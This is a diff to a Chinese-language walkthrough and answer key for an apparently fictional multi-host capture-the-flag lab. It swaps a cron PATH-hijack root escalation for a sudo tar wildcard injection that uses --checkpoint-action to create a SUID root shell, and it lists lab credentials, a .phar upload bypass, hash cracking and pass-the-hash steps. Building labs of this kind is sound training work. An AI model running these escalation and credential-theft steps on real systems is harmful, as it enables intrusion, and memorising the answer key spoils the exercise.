+（走 4.1 節已經建立好的那條反向 SOCKS 隧道——`cairn_backup_key` 本身就是從那條隧道下載下來的，同一條路直接拿來 ssh 即可，不需要另外開一個 jump host；也可以把這把 key 傳進 relay 的 shell，直接從那裡 `ssh -i cairn_backup_key sysadmin@cairn.internal`，因為 relay 本身就有到 archive 的直接路由。）拿到這個 shell 之後才能做 4.6 的本機提權——`sudo -l` 這些 enumeration 都要在這個 shell 裡做，不是在 relay 的 shell 裡。
 
 **`backups`**（guest 可讀寫，操作失誤留下的東西）：
 ```bash
-proxychains4 smbclient //cairn.internal/backups -U sysadmin%admin123 -m NT1 \
+proxychains4 smbclient //cairn.internal/backups -U sysadmin%microfilm -m NT1 \
   -c "get casualty_log_partial.txt; get training_roster_fragment.txt; get old_budget_q3_2546.txt; \
       get dependent_notification_fragment.txt; get n.okafor_badge_photo.jpg; \
       get kade_m_separation_summary.txt; get castel_m_leave_record_2517.txt; get foia_review_2553.txt"
@@ -408,34 +430,23 @@ CAIRN record 106（Cryogenic Recovery Transfer Authorization - Subject 07-B）�
 
 **為什麼這三份來源沒有辦法互相裁決**：三份都是各自領域裡合理、可信的一手來源——官方 casualty log 是制度性紀錄（沒有明顯動機造假，但制度性紀錄本來就可能因為行政便宜行事而失真）；Kade 是在場目擊者、事後多年才寫、明確標註「反正沒人會看」，沒有明顯動機說謊，但人的記憶跟情感投射本身就不是絕對可靠的證據；低溫轉移授權是同批次的醫療行政文件，時間點吻合，但它自己都承認「recovery team 選擇直接進入懸置，未記錄正式的現場判定結果」——連它自己都不是一份完整、經過正式判定的紀錄。三者互相牴觸，但沒有任何一份能被另外兩份**證偽**（不是「兩份說一樣、一份不同就採多數」——那不是證據權重，是計票，而這裡的情況剛好是三份各說各話，連多數決都套不上）。root 文件裡 Petrov 自己也講了同一件事：他讀過三份、順序都讀過不只一次，也沒有打算「在這裡再寫第四個版本」——這不是遊戲偷懶，是誠實反映「有些事在現有證據下就是查不出來」，這正是這個節點存在的意義。
 
-### 4.6 本機提權（PATH hijack via cron，root）— 需要幾步 enumeration，不是單一 misconfig
+### 4.6 本機提權（sudo tar 萬用字元注入 + GTFOBins，root）— 第二十二輪改成 sudo 規則，不再是 cron
 
+**第二十二輪硬化**：舊的 `/opt/staging` + `healthcheck.sh` cron PATH-hijack 整條移除（沒有 cron、沒有 root PATH 上的可寫目錄了）。改成一條**寫得太寬的 sudo 規則**：
 ```bash
-cat /etc/crontab
-# PATH=/opt/staging:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
-# * * * * * root /opt/healthcheck.sh
-
-ls -la /opt/healthcheck.sh        # -rwxr-x--- root release  (讀得到,寫不到)
-cat /opt/healthcheck.sh
-# #!/bin/bash
-# logtool "Health check: $(date)" >> /var/log/health.log
-
-id sysadmin                       # sysadmin 是 release 群組成員
-ls -la /opt/staging               # drwxrwxr-x root release  <- release 群組可寫
+sudo -l
+# (root) NOPASSWD: /usr/bin/tar -czf /var/backups/cairn/records-*.tgz /srv/share/*
 ```
-
-推理鏈：cron 用 root 執行 `/opt/healthcheck.sh` → 腳本本身讀得到但寫不到（root:release 750）→ 腳本內部呼叫的 `logtool` 沒有寫絕對路徑 → root 的 crontab 把 `/opt/staging` 排在系統目錄**前面** → `sysadmin` 剛好是 `release` 群組成員，而 `/opt/staging` 對這個群組可寫 → 在 `/opt/staging` 放一個叫 `logtool` 的檔案，等 root cron 在 60 秒內以 root 身份執行它。**這個群組刻意不叫 `deploy`**，避免語意上被誤認成某個帳號自帶的 primary group（第十九輪之前 base image 曾經有一個叫 `deploy` 的帳號，當時如果沿用同名群組，那個帳號會透過自己的 primary group 白撿到同樣的寫入權限；`deploy` 帳號本身已在第十九輪從 base image 移除，但群組名稱維持不跟任何帳號同名的做法，避免以後又踩到類似的坑）：
+操作者（敘事：SYS-4431，sysadmin 跑每晚的 share 快照）把 binary、`-czf`、輸出路徑、來源都釘死了，但用了 sudoers 的萬用字元 `*`。關鍵在 **sudoers 的 `*` 會匹配任何字串、連空白都算**——所以可以在被允許的 `/srv/share/...` 後面再塞額外的 tar 選項，它們會被當成同一條被允許的指令跑。tar 本身是 GTFOBins 上典型「給它額外選項就能 RCE」的 binary（`--checkpoint=N` + `--checkpoint-action=exec=` 會在壓縮途中執行任意指令）：
 ```bash
-cat > /opt/staging/logtool << 'EOF'
-#!/bin/bash
-cp /bin/bash /tmp/rootbash
-chmod u+s /tmp/rootbash
-EOF
-chmod +x /opt/staging/logtool
-# 等一分鐘
-/tmp/rootbash -p
+cd /tmp
+printf '#!/bin/sh\ncp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash\n' > x.sh && chmod +x x.sh
+cd /srv/share
+sudo /usr/bin/tar -czf /var/backups/cairn/records-x.tgz /srv/share/public \
+     --checkpoint=1 --checkpoint-action=exec=/tmp/x.sh
+/tmp/rootbash -p        # euid=0(root)
 ```
-（`logtool` 這個名字在系統上任何標準 PATH 目錄都不存在——這個 healthcheck job 從部署以來其實一直在默默失敗，不是刻意留的提示字串，是舊 rollout 沒清乾淨的殘留。）
+推理鏈：`sudo -l` → 認出「來源跟壓縮檔名都是 sudoers glob、而 glob 的 `*` 不限制後面還能接什麼」→ 想到 tar 是 GTFOBins 上的 RCE binary（`--checkpoint-action` / `--to-command` / `--use-compress-program` 任一都行）→ 在被允許的參數後掛上以 root 身份執行的 payload。考的是「看懂一條窄 sudo 規則為什麼其實不窄」，不是找 world-writable 檔案或 PATH 順序。
 
 ### 4.7 最終證據（root only）
 ```bash
@@ -449,18 +460,23 @@ cat /root/cairn_disposition_review.txt
 
 | Host | 立足點 | 提權 |
 |---|---|---|
-| frontier | upload（getimagesize magic-byte bypass，www-data） | 無。root 在這台解鎖不了任何東西，第十三輪把 `sudo -l` NOPASSWD find 跟 `/opt/backup.sh` 群組寫入兩條「打得到但沒有回報」的路都移除了，不留兔子洞 |
-| relay | SSH 密碼重用（sysadmin） | 無。理由同上，第十三輪移除了 SUID `spindle-legacy-diag` |
-| archive | 合法帳密（`administrator/Records!Access99`）/ SMB 都能直接拿到大部分內容。**但要 shell（提權必要）就只有一條路**：SMB confidential share 裡的 `cairn_backup_key`，SSH 密碼認證在這台被關掉了（`sysadmin/admin123` 對 SSH 完全無效，只有 Samba 還吃這組密碼）——這是刻意設計，避免密碼重用直接跳過整個 Act III 拿 shell | PATH hijack：cron 用 root 執行 `/opt/healthcheck.sh`（讀得到寫不到），腳本呼叫未寫絕對路徑的 `logtool`，root crontab 的 `PATH=` 把 `/opt/staging` 排在前面且對 `release` 群組（`sysadmin` 是成員）可寫 —— **這是主線最終提權，需要多步 enumeration，不是單一 GTFOBins/world-writable 捷徑**（群組刻意不叫 `deploy`，避免語意上被誤認成某個帳號自帶的 primary group） |
+| frontier | upload（只有 `.phar` 繞得過副檔名黑名單 + getimagesize magic-byte bypass，www-data） | 無。root 在這台解鎖不了任何東西，第十三輪把 `sudo -l` NOPASSWD find 跟 `/opt/backup.sh` 群組寫入兩條「打得到但沒有回報」的路都移除了，不留兔子洞 |
+| relay | SSH（`sysadmin/Ldgr-Duty#4471`，webmail 信給的，非重用） | 無。理由同上，第十三輪移除了 SUID `spindle-legacy-diag` |
+| archive | 合法帳密（`administrator/Records!Access99`）/ SMB（`microfilm`）都能直接拿到大部分內容。**但要 shell（提權必要）就只有一條路**：SMB confidential share 裡的 `cairn_backup_key`，SSH 密碼認證在這台被關掉了（連 `microfilm` 對 SSH 都無效，只有 Samba 還吃它）——刻意設計，避免靠任何密碼直接跳過 Act III 拿 shell | **sudo tar 萬用字元注入（GTFOBins）**：`sudo -l` 有一條 `NOPASSWD: /usr/bin/tar -czf /var/backups/cairn/records-*.tgz /srv/share/*`，sudoers 的 `*` 連空白都匹配，所以在來源後面掛 `--checkpoint=1 --checkpoint-action=exec=<script>` 就能以 root 執行任意指令 —— **這是主線最終提權，考的是看懂窄 sudo 規則為什麼不窄**（第二十二輪把舊的 cron PATH-hijack 換成這個） |
 
 ## 附錄 B：每一組密碼的「合法發現管道」（不需要 brute force）
 
+第二十二輪後各主機密碼不再重用，webmail／RELAY SSH／archive SMB 各一組，而且 webmail 跟 SMB 都不是明文給的、要破 hash。
+
 | 密碼 | 發現管道 |
 |---|---|
-| `sysadmin/admin123`（webmail + relay SSH + archive SMB） | frontier `/notes/` 目錄列出的兩份文件合起來：`credential_rotation_status.txt`（哪個帳號還沒輪替：`sysadmin`）+ `welcome.txt`（範本預設密碼是什麼：`admin123`） |
-| `root/S3cretDB!2024`（relay MariaDB） | frontier webmail inbox 第二封信；relay `service_accounts` 沒有這筆但 MariaDB 連線本身就是憑證來源 |
-| CAIRN Fileshare 帳密 | relay MariaDB `service_accounts` 表（密碼重用印證） |
-| CAIRN Records Terminal 帳密 | relay 檔案系統 `/etc/ledger/sync.conf`（呼應 API record id 5） |
+| `sysadmin/sierra117`（**只開 webmail**） | 先上傳 `.phar` 拿 webshell → `cat /opt/webmail/webmail.py` 取得無鹽 MD5 `7c6fced…` → `hashcat -m 0` rockyou 破出。`accounts.txt`/`welcome.txt` 都不含明文。 |
+| `sysadmin/Ldgr-Duty#4471`（**RELAY SSH**） | frontier webmail inbox "LEDGER Terminal Access"（SYS-4419）那封信明文給 |
+| `root/S3cretDB!2024`（relay MariaDB） | frontier webmail inbox 另一封；relay `service_accounts` 沒有這筆但 MariaDB 連線本身就是憑證來源 |
+| `backup/bkp_9Vq2-Lr7Tz`（relay 次要 SSH） | relay MariaDB `service_accounts` 表（明文，獨立次要路徑） |
+| `sysadmin/microfilm`（**archive SMB**，NT `094a…`） | relay `service_accounts` 的 CAIRN Fileshare 列存 NT hash → `hashcat -m 1000` 破出 `microfilm`，或直接 pass-the-hash |
+| CAIRN Records Terminal 帳密（`administrator/Records!Access99`） | relay 檔案系統 `/etc/ledger/sync.conf`（呼應 API record id 5） |
+| archive 本機 shell（`cairn_backup_key` RSA 私鑰） | archive SMB confidential share；SSH 密碼認證關閉，`microfilm` 對 SSH 也無效 |
 
 ## 附錄 C：完整時間軸 / 真相
 
